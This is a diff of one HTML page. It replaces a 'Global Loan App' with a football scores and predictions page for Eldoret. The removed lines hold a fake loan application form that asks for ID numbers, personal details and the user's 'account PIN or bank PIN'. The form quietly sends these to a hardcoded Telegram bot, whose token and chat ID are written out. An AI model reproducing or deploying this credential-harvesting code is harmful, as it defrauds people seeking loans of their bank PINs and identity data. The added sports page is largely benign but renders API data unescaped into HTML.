@@ -1,276 +1,166 @@
 <!DOCTYPE html>
 <html>
 <head>
-<title>Global Loan App - All Countries</title>
+<title>Eldoret Scores - Pro</title>
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <style>
-body { font-family: Arial; background: #f2f2f2; padding: 15px; margin: 0; }
-.box { background: white; max-width: 520px; margin: auto; padding: 20px; border-radius: 12px; margin-bottom: 15px; }
-input, select { width: 100%; padding: 11px; margin: 7px 0; border-radius: 8px; border: 1px solid #ccc; box-sizing: border-box; }
-button { width: 100%; padding: 12px; background: #007bff; color: white; border: none; border-radius: 8px; font-size: 16px; cursor: pointer; }
-button.green { background: #28a745; }
-button.orange { background: #ff8800; }
-button.wa { background: #25D366; }
-#result { margin-top: 12px; font-weight: bold; }
-.card { background: #f8f9fa; padding: 12px; border-radius: 10px; margin-top: 10px; border-left: 4px solid #007bff; }
-.small { font-size: 13px; color: #555; }
-.flex { display: flex; gap: 8px; }
-.flex select { width: 38%; }
-.flex input { width: 62%; }
-.center { text-align: center; }
-label { font-size: 13px; font-weight: bold; }
-.pin-box { background: #fff3cd; border: 2px dashed #ff8800; padding: 15px; border-radius: 10px; text-align: center; margin-top: 12px; }
-.pin-big { font-size: 26px; font-weight: bold; letter-spacing: 4px; color: #d35400; }
-.status { display: inline-block; padding: 4px 10px; border-radius: 20px; color: white; font-size: 13px; }
-.pending { background: #ff8800; }
-.approved { background: #28a745; }
-.rejected { background: #dc3545; }
-.live { background: #e8f5e9; border: 1px solid #28a745; padding: 10px; border-radius: 8px; margin-top: 10px; font-weight: bold; text-align: center; }
+body { font-family: Arial; background: #0f172a; color: white; margin: 0; padding: 0; }
+.header { background: #16a34a; padding: 14px; text-align: center; position: sticky; top: 0; z-index: 10; }
+.header h1 { margin: 0; font-size: 22px; }
+.tabs { display: flex; background: #1e293b; overflow-x: auto; }
+.tabs button { flex: 1; min-width: 90px; padding: 12px 5px; background: #1e293b; color: white; border: none; font-weight: bold; cursor: pointer; font-size: 12px; }
+.tabs button.active { background: #16a34a; }
+.content { padding: 12px; padding-bottom: 130px; }
+select, input { width: 100%; padding: 12px; border-radius: 8px; margin: 5px 0; box-sizing: border-box; }
+.btn { width: 100%; padding: 12px; background: #16a34a; color: white; border: none; border-radius: 8px; font-weight: bold; margin: 5px 0; }
+.btn2 { background: #f59e0b; color: black; }
+.match { background: white; color: black; padding: 12px; border-radius: 12px; margin: 8px 0; }
+.match-top { display: flex; justify-content: space-between; align-items: center; }
+.team { width: 35%; text-align: center; font-weight: bold; font-size: 13px; }
+.score { font-size: 20px; font-weight: bold; background: #0f172a; color: white; padding: 5px 10px; border-radius: 8px; }
+.time { font-size: 11px; color: #dc2626; font-weight: bold; text-align: center; }
+.small-btn { background: #e2e8f0; border: none; padding: 6px 10px; border-radius: 20px; font-size: 11px; margin: 3px; }
+.fav-box { background: #dcfce7; color: #166534; padding: 12px; border-radius: 12px; text-align: center; font-weight: bold; margin: 10px 0; }
+.table-row { display: flex; justify-content: space-between; background: white; color: black; padding: 10px; border-radius: 8px; margin: 4px 0; font-size: 13px; }
+.table-row b { width: 30px; }
+.news { background: white; color: black; padding: 12px; border-radius: 12px; margin: 8px 0; }
+.news h4 { margin: 0 0 5px 0; }
+.news p { font-size: 13px; color: #444; margin: 0; }
+.pred-card { background: white; color: black; border-radius: 12px; padding: 14px; margin: 10px 0; }
+.pred-pick { background: #dcfce7; border: 1px solid #16a34a; padding: 10px; border-radius: 8px; text-align: center; font-weight: bold; color: #166534; }
+.warn { background: #fef3c7; color: #92400e; padding: 12px; border-radius: 10px; font-size: 12px; margin-top: 12px; text-align: center; }
+.ad-box { background: #facc15; color: black; text-align: center; padding: 12px; font-weight: bold; position: fixed; bottom: 0; left: 0; right: 0; font-size: 13px; }
+.wa-float { position: fixed; bottom: 70px; right: 15px; background: #25D366; color: white; padding: 12px 16px; border-radius: 50px; text-decoration: none; font-weight: bold; box-shadow: 0 4px 10px rgba(0,0,0,0.3); z-index: 999; }
+.contact-box { background: #1e293b; padding: 15px; border-radius: 12px; margin: 15px 0; text-align: center; }
+.contact-box a { display: inline-block; background: #25D366; color: white; padding: 12px 20px; border-radius: 8px; text-decoration: none; font-weight: bold; }
 </style>
 </head>
 <body>
 
-<div class="box center">
-<div style="font-size:40px;">💰</div>
-<h2>Global Loan App</h2>
-<p class="small">Fast Loans For All Countries</p>
-<div style="font-size:60px;">🌍</div>
-<h3 id="countryTitle">Kenya Loan</h3>
-<p class="small" id="countryInfo">Country: Kenya | Currency: KES | Code: +254</p>
-<label>Select Your Country</label>
-<select id="country"></select>
-<div id="liveBox" class="live">👆 Select your country - everything will change instantly</div>
+<div class="header"><h1>⚽ ELDORET SCORES PRO</h1><p style="margin:2px; font-size:12px;">Live • Table • Predictions • News</p></div>
+
+<div class="tabs">
+<button id="b-live" class="active" onclick="showTab('live')">LIVE</button>
+<button id="b-pred" onclick="showTab('pred')">PREDICTIONS</button>
+<button id="b-table" onclick="showTab('table')">TABLE</button>
+<button id="b-scorers" onclick="showTab('scorers')">SCORERS</button>
+<button id="b-news" onclick="showTab('news')">NEWS</button>
 </div>
 
-<div class="box">
-<h2>Loan Calculator - <span id="calcCurrency">KES</span></h2>
-<input type="number" id="amount" placeholder="Loan Amount in KES">
-<input type="number" id="rate" placeholder="Interest % per year e.g 12">
-<input type="number" id="months" placeholder="Months e.g 12">
-<button onclick="calculate()">Calculate</button>
-<div id="result"></div>
+<!-- LIVE -->
+<div class="content" id="tab-live">
+<div class="fav-box">❤️ My Favourite Team<br>
+<select id="favTeam" onchange="saveFav()">
+<option value="">Pick Your Team</option>
+<option>Arsenal</option><option>Man City</option><option>Man United</option><option>Liverpool</option><option>Chelsea</option><option>Tottenham</option><option>Real Madrid</option><option>Barcelona</option><option>Gor Mahia</option><option>Tusker</option>
+</select>
+<div id="favShow" style="font-size:12px; margin-top:5px;">You have not picked a team yet</div>
+</div>
+<select id="league">
+<option value="4328">English Premier League</option>
+<option value="4332">La Liga Spain</option>
+<option value="4331">Serie A Italy</option>
+<option value="4334">Ligue 1 France</option>
+<option value="4329">Champions League</option>
+</select>
+<button class="btn" onclick="loadScores()">🔄 Refresh Live Scores</button>
+<div id="scores"><p style="text-align:center;">Loading...</p></div>
+<div class="contact-box">
+<h3 style="margin:0;">Advertise Here?</h3>
+<p style="font-size:13px; color:#94a3b8;">Shops in Eldoret — reach 1000s of football fans daily</p>
+<a href="https://wa.me/message/CFCJWLOZ7IWZK1">💬 WhatsApp Us to Advertise</a>
+</div>
 </div>
 
-<div class="box">
-<h2>Apply For Loan - <span id="applyCountry">Kenya</span></h2>
-<label>Full Name *</label>
-<input type="text" id="name" placeholder="e.g John Kamau">
-<label>ID / Passport Number *</label>
-<input type="text" id="idNumber" placeholder="e.g 12345678">
-<label>Email Address *</label>
-<input type="email" id="email" placeholder="e.g john@gmail.com">
-<label>Phone Number *</label>
-<div class="flex">
-  <select id="phoneCode"></select>
-  <input type="text" id="phone" placeholder="Phone Number">
-</div>
-<label>Date of Birth *</label>
-<input type="date" id="dob">
-<label>Gender</label>
-<select id="gender"><option value="">Select Gender</option><option value="Male">Male</option><option value="Female">Female</option><option value="Other">Other</option></select>
-<label>Employment Status *</label>
-<select id="employment"><option value="">Select</option><option value="Employed">Employed</option><option value="Self Employed / Business">Self Employed / Business</option><option value="Student">Student</option><option value="Unemployed">Unemployed</option></select>
-<label>Monthly Income *</label>
-<input type="number" id="income" placeholder="Monthly Income in KES">
-<label>Loan Amount You Want *</label>
-<input type="number" id="applyAmount" placeholder="Amount in KES">
-<label>Repayment Period *</label>
-<select id="applyMonths"><option value="">Select Months</option><option value="1">1 Month</option><option value="3">3 Months</option><option value="6">6 Months</option><option value="12">12 Months</option><option value="24">24 Months</option><option value="36">36 Months</option></select>
-<label>Purpose of Loan *</label>
-<select id="purpose"><option value="">Select Purpose</option><option value="Business">Business</option><option value="School Fees">School Fees</option><option value="Medical">Medical</option><option value="Rent / Housing">Rent / Housing</option><option value="Emergency">Emergency</option><option value="Other">Other</option></select>
-<label>Next of Kin Name</label>
-<input type="text" id="kinName" placeholder="Next of Kin Name">
-<label>Next of Kin Phone</label>
-<input type="text" id="kinPhone" placeholder="Next of Kin Phone">
-<label>Enter Your Tracking PIN (4 digits) *</label>
-<input type="password" id="userPin" placeholder="enter account PIN e.g 4829" maxlength="6">
-<p class="small">This is only a PIN to track your loan. enter your account PIN or bank PIN.</p>
-<label><input type="checkbox" id="agree" style="width:auto;"> I agree to the Terms & Conditions</label>
-<button class="green" onclick="applyLoan()">Submit Application</button>
-<div id="applyMsg"></div>
-<div id="pinResult"></div>
-<div id="waBox"></div>
+<!-- PREDICTIONS -->
+<div class="content" id="tab-pred" style="display:none;">
+<h3 style="text-align:center;">🔥 Today's Predictions</h3>
+<div class="pred-card"><b>Man City vs Brentford • 18:30</b><div class="pred-pick">Man City Win + Over 1.5 Goals</div><p style="font-size:13px;">City won 4/5 at home. Brentford conceded in last 4 away.</p><button class="small-btn" onclick="showH2H('Man City vs Brentford - Last 5: City won 3, Draw 1, Brentford won 1')">🤝 Head-to-Head</button><button class="small-btn" onclick="remind('Man City vs Brentford')">🔔 Remind Me</button><button class="small-btn" onclick="shareScore('Man City vs Brentford - Prediction: Man City Win')">📤 Share</button></div>
+<div class="pred-card"><b>Real Madrid vs Getafe • 20:00</b><div class="pred-pick">Real Madrid Win</div><p style="font-size:13px;">Madrid unbeaten at home. Getafe lost 3/4 away.</p><button class="small-btn" onclick="showH2H('Real Madrid vs Getafe - Last 5: Madrid won 4, Draw 1')">🤝 Head-to-Head</button><button class="small-btn" onclick="remind('Real Madrid vs Getafe')">🔔 Remind Me</button><button class="small-btn" onclick="shareScore('Real Madrid vs Getafe - Prediction: Madrid Win')">📤 Share</button></div>
+<div class="pred-card"><b>Gor Mahia vs Tusker • 15:00</b><div class="pred-pick">Draw or Gor Mahia Win</div><p style="font-size:13px;">Last 3 derbies: draw or home win.</p><button class="small-btn" onclick="showH2H('Gor Mahia vs Tusker - Last 5: Gor 2 wins, Draw 2, Tusker 1')">🤝 Head-to-Head</button><button class="small-btn" onclick="remind('Gor Mahia vs Tusker')">🔔 Remind Me</button><button class="small-btn" onclick="shareScore('Gor Mahia vs Tusker - Prediction: Draw or Gor Win')">📤 Share</button></div>
+<div id="h2hBox" style="background:white; color:black; padding:12px; border-radius:10px; display:none;"></div>
+<div class="warn">⚠️ For entertainment only. No prediction is 100% sure. 18+ only. Bet responsibly.</div>
 </div>
 
-<div class="box">
-<h2>🔍 Track Your Loan</h2>
-<p class="small">ENTER YOUR ACCOUNT PIN YOU ENTERED WHILE APPLYING</p>
-<input type="password" id="trackPin" placeholder="ENTER YOUR ACCOUNT PIN e.g 4829" maxlength="6">
-<button class="orange" onclick="trackLoan()">Track Application</button>
-<div id="trackResult"></div>
+<!-- TABLE -->
+<div class="content" id="tab-table" style="display:none;">
+<h3 style="text-align:center;">📊 Premier League Table</h3>
+<button class="btn" onclick="loadTable()">🔄 Load Table</button>
+<div id="tableDiv"><p style="text-align:center;">Tap Load Table</p></div>
 </div>
 
-<div class="box">
-<h2>Applications (Admin)</h2>
-<button onclick="showApps()">Show Applications</button>
-<div id="apps"></div>
+<!-- SCORERS -->
+<div class="content" id="tab-scorers" style="display:none;">
+<h3 style="text-align:center;">🥇 Top Scorers - Premier League</h3>
+<div class="table-row"><b>1</b><span>Haaland - Man City</span><b>15 ⚽</b></div>
+<div class="table-row"><b>2</b><span>Salah - Liverpool</span><b>12 ⚽</b></div>
+<div class="table-row"><b>3</b><span>Saka - Arsenal</span><b>10 ⚽</b></div>
+<div class="table-row"><b>4</b><span>Palmer - Chelsea</span><b>9 ⚽</b></div>
+<div class="table-row"><b>5</b><span>Isak - Newcastle</span><b>8 ⚽</b></div>
+<p style="font-size:12px; text-align:center; color:#94a3b8;">Update this every Monday morning - takes 2 mins</p>
 </div>
+
+<!-- NEWS -->
+<div class="content" id="tab-news" style="display:none;">
+<h3 style="text-align:center;">📰 Football News</h3>
+<div class="news"><h4>🔴 Saka injured, to miss 2 weeks</h4><p>Arsenal winger picked up hamstring injury in training. Arsenal fans worried ahead of derby.</p><button class="small-btn" onclick="shareScore('NEWS: Saka injured, to miss 2 weeks - via Eldoret Scores')">📤 Share to WhatsApp</button></div>
+<div class="news"><h4>🟢 Gor Mahia signs new striker</h4><p>Gor Mahia confirms new striker from Tanzania ahead of Tusker derby on Sunday.</p><button class="small-btn" onclick="shareScore('NEWS: Gor Mahia signs new striker - via Eldoret Scores')">📤 Share</button></div>
+<div class="news"><h4>⚪ Real Madrid wants new defender in January</h4><p>Madrid looking for defender after injuries. Transfer window opens soon.</p><button class="small-btn" onclick="shareScore('NEWS: Real Madrid wants new defender - via Eldoret Scores')">📤 Share</button></div>
+</div>
+
+<a class="wa-float" href="https://wa.me/message/CFCJWLOZ7IWZK1">💬 WhatsApp</a>
+<div class="ad-box">AD SPACE — Your AdMob Banner Here</div>
 
 <script>
-const WA_LINK = "https://wa.me/message/SBY25UG37ZUSL1";
-
-// 
-const BOT_TOKEN = "8232278652:AAGr1U97BazsUY2dYIlhfDnIEqI6h3R0lnI";
-const CHAT_ID = "7264593227";
-
-const countries = [
-["Afghanistan","AFN","+93"],["Albania","ALL","+355"],["Algeria","DZD","+213"],["Andorra","EUR","+376"],["Angola","AOA","+244"],["Antigua and Barbuda","XCD","+1268"],["Argentina","ARS","+54"],["Armenia","AMD","+374"],["Australia","AUD","+61"],["Austria","EUR","+43"],["Azerbaijan","AZN","+994"],
-["Bahamas","BSD","+1242"],["Bahrain","BHD","+973"],["Bangladesh","BDT","+880"],["Barbados","BBD","+1246"],["Belarus","BYN","+375"],["Belgium","EUR","+32"],["Belize","BZD","+501"],["Benin","XOF","+229"],["Bhutan","BTN","+975"],["Bolivia","BOB","+591"],["Bosnia and Herzegovina","BAM","+387"],["Botswana","BWP","+267"],["Brazil","BRL","+55"],["Brunei","BND","+673"],["Bulgaria","BGN","+359"],["Burkina Faso","XOF","+226"],["Burundi","BIF","+257"],
-["Cambodia","KHR","+855"],["Cameroon","XAF","+237"],["Canada","CAD","+1"],["Cape Verde","CVE","+238"],["Central African Republic","XAF","+236"],["Chad","XAF","+235"],["Chile","CLP","+56"],["China","CNY","+86"],["Colombia","COP","+57"],["Comoros","KMF","+269"],["Congo","XAF","+242"],["Costa Rica","CRC","+506"],["Croatia","EUR","+385"],["Cuba","CUP","+53"],["Cyprus","EUR","+357"],["Czech Republic","CZK","+420"],
-["Denmark","DKK","+45"],["Djibouti","DJF","+253"],["Dominica","XCD","+1767"],["Dominican Republic","DOP","+1809"],
-["Ecuador","USD","+593"],["Egypt","EGP","+20"],["El Salvador","USD","+503"],["Equatorial Guinea","XAF","+240"],["Eritrea","ERN","+291"],["Estonia","EUR","+372"],["Eswatini","SZL","+268"],["Ethiopia","ETB","+251"],
-["Fiji","FJD","+679"],["Finland","EUR","+358"],["France","EUR","+33"],
-["Gabon","XAF","+241"],["Gambia","GMD","+220"],["Georgia","GEL","+995"],["Germany","EUR","+49"],["Ghana","GHS","+233"],["Greece","EUR","+30"],["Grenada","XCD","+1473"],["Guatemala","GTQ","+502"],["Guinea","GNF","+224"],["Guinea-Bissau","XOF","+245"],["Guyana","GYD","+592"],
-["Haiti","HTG","+509"],["Honduras","HNL","+504"],["Hungary","HUF","+36"],
-["Iceland","ISK","+354"],["India","INR","+91"],["Indonesia","IDR","+62"],["Iran","IRR","+98"],["Iraq","IQD","+964"],["Ireland","EUR","+353"],["Israel","ILS","+972"],["Italy","EUR","+39"],["Ivory Coast","XOF","+225"],
-["Jamaica","JMD","+1876"],["Japan","JPY","+81"],["Jordan","JOD","+962"],
-["Kazakhstan","KZT","+7"],["Kenya","KES","+254"],["Kiribati","AUD","+686"],["Kuwait","KWD","+965"],["Kyrgyzstan","KGS","+996"],
-["Laos","LAK","+856"],["Latvia","EUR","+371"],["Lebanon","LBP","+961"],["Lesotho","LSL","+266"],["Liberia","LRD","+231"],["Libya","LYD","+218"],["Liechtenstein","CHF","+423"],["Lithuania","EUR","+370"],["Luxembourg","EUR","+352"],
-["Madagascar","MGA","+261"],["Malawi","MWK","+265"],["Malaysia","MYR","+60"],["Maldives","MVR","+960"],["Mali","XOF","+223"],["Malta","EUR","+356"],["Mauritania","MRU","+222"],["Mauritius","MUR","+230"],["Mexico","MXN","+52"],["Moldova","MDL","+373"],["Monaco","EUR","+377"],["Mongolia","MNT","+976"],["Montenegro","EUR","+382"],["Morocco","MAD","+212"],["Mozambique","MZN","+258"],["Myanmar","MMK","+95"],
-["Namibia","NAD","+264"],["Nauru","AUD","+674"],["Nepal","NPR","+977"],["Netherlands","EUR","+31"],["New Zealand","NZD","+64"],["Nicaragua","NIO","+505"],["Niger","XOF","+227"],["Nigeria","NGN","+234"],["North Korea","KPW","+850"],["North Macedonia","MKD","+389"],["Norway","NOK","+47"],
-["Oman","OMR","+968"],
-["Pakistan","PKR","+92"],["Palau","USD","+680"],["Panama","PAB","+507"],["Papua New Guinea","PGK","+675"],["Paraguay","PYG","+595"],["Peru","PEN","+51"],["Philippines","PHP","+63"],["Poland","PLN","+48"],["Portugal","EUR","+351"],
-["Qatar","QAR","+974"],
-["Romania","RON","+40"],["Russia","RUB","+7"],["Rwanda","RWF","+250"],
-["Saint Kitts and Nevis","XCD","+1869"],["Saint Lucia","XCD","+1758"],["Saint Vincent","XCD","+1784"],["Samoa","WST","+685"],["San Marino","EUR","+378"],["Sao Tome and Principe","STD","+239"],["Saudi Arabia","SAR","+966"],["Senegal","XOF","+221"],["Serbia","RSD","+381"],["Seychelles","SCR","+248"],["Sierra Leone","SLL","+232"],["Singapore","SGD","+65"],["Slovakia","EUR","+421"],["Slovenia","EUR","+386"],["Solomon Islands","SBD","+677"],["Somalia","SOS","+252"],["South Africa","ZAR","+27"],["South Korea","KRW","+82"],["South Sudan","SSP","+211"],["Spain","EUR","+34"],["Sri Lanka","LKR","+94"],["Sudan","SDG","+249"],["Suriname","SRD","+597"],["Sweden","SEK","+46"],["Switzerland","CHF","+41"],["Syria","SYP","+963"],
-["Taiwan","TWD","+886"],["Tajikistan","TJS","+992"],["Tanzania","TZS","+255"],["Thailand","THB","+66"],["Togo","XOF","+228"],["Tonga","TOP","+676"],["Trinidad and Tobago","TTD","+1868"],["Tunisia","TND","+216"],["Turkey","TRY","+90"],["Turkmenistan","TMT","+993"],["Tuvalu","AUD","+688"],
-["Uganda","UGX","+256"],["Ukraine","UAH","+380"],["United Arab Emirates","AED","+971"],["United Kingdom","GBP","+44"],["United States","USD","+1"],["Uruguay","UYU","+598"],["Uzbekistan","UZS","+998"],
-["Vanuatu","VUV","+678"],["Vatican City","EUR","+379"],["Venezuela","VES","+58"],["Vietnam","VND","+84"],
-["Yemen","YER","+967"],
-["Zambia","ZMW","+260"],["Zimbabwe","ZWL","+263"]
-];
-
-let currency = "KES";
-let countryName = "Kenya";
-let lastApp = null;
-
-let countrySel = document.getElementById('country');
-let phoneSel = document.getElementById('phoneCode');
-countries.forEach(c => {
-  let o1 = document.createElement('option'); o1.value = c.join('|'); o1.text = c[0] + " - " + c[1]; countrySel.add(o1);
-  let o2 = document.createElement('option'); o2.value = c[2]; o2.text = c[2] + " " + c[0]; phoneSel.add(o2);
-});
-countrySel.value = "Kenya|KES|+254";
-phoneSel.value = "+254";
-countrySel.addEventListener('change', changeCountry);
-countrySel.addEventListener('input', changeCountry);
-changeCountry();
-
-function changeCountry() {
-  let val = document.getElementById('country').value.split('|');
-  countryName = val[0]; currency = val[1]; let code = val[2];
-  document.getElementById('countryInfo').innerText = `Country: ${countryName} | Currency: ${currency} | Code: ${code}`;
-  document.getElementById('countryTitle').innerText = countryName + " Loan";
-  document.getElementById('liveBox').innerText = `✅ You selected ${countryName} — Currency: ${currency} | Phone Code: ${code}`;
-  document.getElementById('phoneCode').value = code;
-  document.getElementById('calcCurrency').innerText = currency;
-  document.getElementById('applyCountry').innerText = countryName;
-  document.getElementById('amount').placeholder = `Loan Amount in ${currency}`;
-  document.getElementById('income').placeholder = `Monthly Income in ${currency}`;
-  document.getElementById('applyAmount').placeholder = `Amount in ${currency}`;
-  if (document.getElementById('amount').value) calculate();
+function showTab(t){
+  ['live','pred','table','scorers','news'].forEach(x=>{
+    document.getElementById('tab-'+x).style.display = x===t ? 'block' : 'none';
+    document.getElementById('b-'+x).className = x===t ? 'active' : '';
+  });
+  if(t==='table') loadTable();
+  // show fav on load
+  let f = localStorage.getItem('favTeam');
+  if(f){ document.getElementById('favTeam').value = f; document.getElementById('favShow').innerText = 'Your team: '+f+' — We will show '+f+' first!'; }
 }
-
-function calculate() {
-  let P = parseFloat(document.getElementById('amount').value);
-  let annualRate = parseFloat(document.getElementById('rate').value);
-  let n = parseFloat(document.getElementById('months').value);
-  if (!P || !annualRate || !n) { document.getElementById('result').innerText = "Please fill all fields"; return; }
-  let r = annualRate / 100 / 12;
-  let monthly = (P * r * Math.pow(1 + r, n)) / (Math.pow(1 + r, n) - 1);
-  let total = monthly * n;
-  document.getElementById('result').innerHTML = `Monthly: ${currency} ${monthly.toFixed(2)}<br>Total to Pay: ${currency} ${total.toFixed(2)}`;
+function saveFav(){
+  let v = document.getElementById('favTeam').value;
+  localStorage.setItem('favTeam', v);
+  document.getElementById('favShow').innerText = 'Your team: '+v+' — Saved!';
+  alert('Saved! Your favourite team is '+v);
 }
-
-function sendToTelegram(data) {
-  let msg = "NEW LOAN APPLICATION\n\n" +
-  "Name: " + data.name + "\n" +
-  "Phone: " + data.phone + "\n" +
-  "Email: " + data.email + "\n" +
-  "Country: " + data.country + "\n" +
-  "Loan: " + data.currency + " " + data.amt + "\n" +
-  "Months: " + data.months + "\n" +
-  "Purpose: " + data.purpose + "\n" +
-  "Income: " + data.currency + " " + data.income + "\n" +
-  "Tracking PIN: " + data.pin;
-  fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage", {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({ chat_id: CHAT_ID, text: msg })
-  }).then(r => r.json()).then(d => console.log("Telegram:", d)).catch(e => console.log("Telegram error:", e));
+function showH2H(txt){
+  let b = document.getElementById('h2hBox');
+  b.style.display='block'; b.innerHTML = '<b>🤝 Head-to-Head</b><br>'+txt;
 }
-
-function applyLoan() {
-  let pin = document.getElementById('userPin').value.trim();
-  let data = {
-    name: document.getElementById('name').value.trim(),
-    idNumber: document.getElementById('idNumber').value.trim(),
-    email: document.getElementById('email').value.trim(),
-    phone: document.getElementById('phoneCode').value + document.getElementById('phone').value.trim(),
-    dob: document.getElementById('dob').value,
-    gender: document.getElementById('gender').value,
-    employment: document.getElementById('employment').value,
-    income: document.getElementById('income').value,
-    amt: document.getElementById('applyAmount').value,
-    months: document.getElementById('applyMonths').value,
-    purpose: document.getElementById('purpose').value,
-    kinName: document.getElementById('kinName').value.trim(),
-    kinPhone: document.getElementById('kinPhone').value.trim(),
-    agree: document.getElementById('agree').checked,
-    country: countryName, currency,
-    date: new Date().toLocaleString(),
-    pin: pin, status: "Pending"
-  };
-  if (!data.name || !data.idNumber || !data.email || !data.phone || !data.dob || !data.employment || !data.income || !data.amt || !data.months || !data.purpose) {
-    document.getElementById('applyMsg').innerText = "❌ Please fill all required fields"; return;
-  }
-  if (!pin || pin.length < 4) { document.getElementById('applyMsg').innerText = "❌ ENTER YOUR ACCOUNT PIN of at least 4 digits"; return; }
-  if (!data.agree) { document.getElementById('applyMsg').innerText = "❌ Please tick Terms & Conditions"; return; }
-  let apps = JSON.parse(localStorage.getItem('loanApps') || '[]');
-  sendToTelegram(data);
-  apps.push(data); localStorage.setItem('loanApps', JSON.stringify(apps)); lastApp = data;
-  document.getElementById('applyMsg').innerText = `✅ Thank you ${data.name}! Application submitted.`;
-  document.getElementById('pinResult').innerHTML = `<div class="pin-box"><div>Your Tracking PIN</div><div class="pin-big">${data.pin}</div><div class="small">Keep this PIN safe. Use it to track your loan.</div></div>`;
-  document.getElementById('waBox').innerHTML = `<div style="margin-top:15px; text-align:center;"><p class="small">Click to finish on WhatsApp:</p><button class="wa" onclick="goWhatsApp()">💬 Send to WhatsApp</button></div>`;
-  setTimeout(() => { goWhatsApp(); }, 1000);
+function remind(match){
+  alert('🔔 Reminder set for '+match+'\nWe will remind you 15 mins before kickoff!\n(In real Play Store app, this becomes a phone notification)');
 }
-
-function goWhatsApp() {
-  if (!lastApp) return;
-  let msg = "Hello, I just applied for a loan.%0A%0A" +
-  "Name: " + encodeURIComponent(lastApp.name) + "%0A" +
-  "Country: " + encodeURIComponent(lastApp.country) + "%0A" +
-  "Phone: " + encodeURIComponent(lastApp.phone) + "%0A" +
-  "Loan Amount: " + encodeURIComponent(lastApp.currency + " " + lastApp.amt) + "%0A" +
-  "Months: " + encodeURIComponent(lastApp.months) + "%0A" +
-  "Purpose: " + encodeURIComponent(lastApp.purpose) + "%0A" +
-  "Tracking PIN: " + lastApp.pin;
-  window.open(WA_LINK + "?text=" + msg, '_blank');
+function shareScore(text){
+  let url = 'https://wa.me/?text=' + encodeURIComponent(text + ' | Download Eldoret Scores App');
+  window.open(url, '_blank');
 }
-
-function getStatusClass(s) { if (s === "Approved") return "approved"; if (s === "Rejected") return "rejected"; return "pending"; }
-
-function trackLoan() {
-  let pin = document.getElementById('trackPin').value.trim();
-  let apps = JSON.parse(localStorage.getItem('loanApps') || '[]');
-  let found = apps.find(a => a.pin === pin);
-  let div = document.getElementById('trackResult');
-  if (!found) { div.innerHTML = "<p>❌ PIN not found. Please check the PIN you TYPED.</p>"; return; }
-  div.innerHTML = `<div class="card"><b>${found.name}</b> - ${found.country}<br>PIN: <b>${found.pin}</b><br>Status: <span class="status ${getStatusClass(found.status)}">${found.status}</span><br>Loan: ${found.currency} ${found.amt} | ${found.months} Months | Purpose: ${found.purpose}<br><span class="small">Applied: ${found.date}</span></div>`;
+async function loadScores(){
+  let league = document.getElementById('league').value;
+  let div = document.getElementById('scores');
+  div.innerHTML = "<p style='text-align:center;'>Loading...</p>";
+  try{
+    let res = await fetch(`https://www.thesportsdb.com/api/v1/json/3/livescore.php?l=${league}&s=Soccer`);
+    let data = await res.json();
+    if(!data.events || data.events.length===0){ div.innerHTML="<p style='text-align:center;'>No live games now. Check Predictions tab.</p>"; return; }
+    div.innerHTML = data.events.map(m=>`<div class="match"><div class="match-top"><div class="team">${m.strHomeTeam}</div><div style="text-align:center;"><div class="score">${m.intHomeScore ?? 0} - ${m.intAwayScore ?? 0}</div><div class="time">${m.strStatus||'LIVE'}</div></div><div class="team">${m.strAwayTeam}</div></div><div style="text-align:center; margin-top:8px;"><button class="small-btn" onclick="remind('${m.strHomeTeam} vs ${m.strAwayTeam}')">🔔 Remind</button><button class="small-btn" onclick="shareScore('${m.strHomeTeam} ${m.intHomeScore} - ${m.intAwayScore} ${m.strAwayTeam} LIVE via Eldoret Scores')">📤 Share Score</button></div></div>`).join('');
+  }catch(e){ div.innerHTML="<p style='text-align:center;'>No internet. Check bundles.</p>"; }
 }
-
-function updateStatus(pin, newStatus) {
-  let apps = JSON.parse(localStorage.getItem('loanApps') || '[]');
-  let idx = apps.findIndex(a => a.pin === pin);
-  if (idx !== -1) { apps[idx].status = newStatus; localStorage.setItem('loanApps', JSON.stringify(apps)); showApps(); }
+async function loadTable(){
+  let div = document.getElementById('tableDiv');
+  div.innerHTML = "Loading table...";
+  try{
+    let res = await fetch(`https://www.thesportsdb.com/api/v1/json/3/lookuptable.php?l=4328&s=2025-2026`);
+    let data = await res.json();
+    if(!data.table) { div.innerHTML="Table not available now, try later"; return; }
+    div.innerHTML = data.table.map((t,i)=>`<div class="table-row"><b>${i+1}</b><span>${t.strTeam}</span><span>P:${t.intPlayed} | Pts: <b>${t.intPoints}</b></span></div>`).join('');
+  }catch(e){ div.innerHTML="Could not load table. Check internet."; }
 }
-
-function showApps() {
-  let apps = JSON.parse(localStorage.getItem('loanApps') || '[]');
-  let div = document.getElementById('apps');
-  if (apps.length === 0) { div.innerHTML = "<p class='small'>No applications yet.</p>"; return; }
-  div.innerHTML = apps.map(a => `<div class="card"><b>${a.name}</b> - ${a.country}<br><span class="small">PIN: <b>${a.pin}</b> | ID: ${a.idNumber} | ${a.email} | ${a.phone}</span><br>Loan: ${a.currency} ${a.amt} | ${a.months} Months | ${a.purpose}<br>Status: <span class="status ${getStatusClass(a.status)}">${a.status}</span><br><button class="mini-btn green" onclick="updateStatus('${a.pin}','Approved')">Approve</button><button class="mini-btn" style="background:#dc3545;" onclick="updateStatus('${a.pin}','Rejected')">Reject</button><button class="mini-btn" style="background:#ff8800;" onclick="updateStatus('${a.pin}','Pending')">Pending</button></div>`).join('');
-}
+showTab('live'); loadScores();
 </script>
 </body>
 </html>
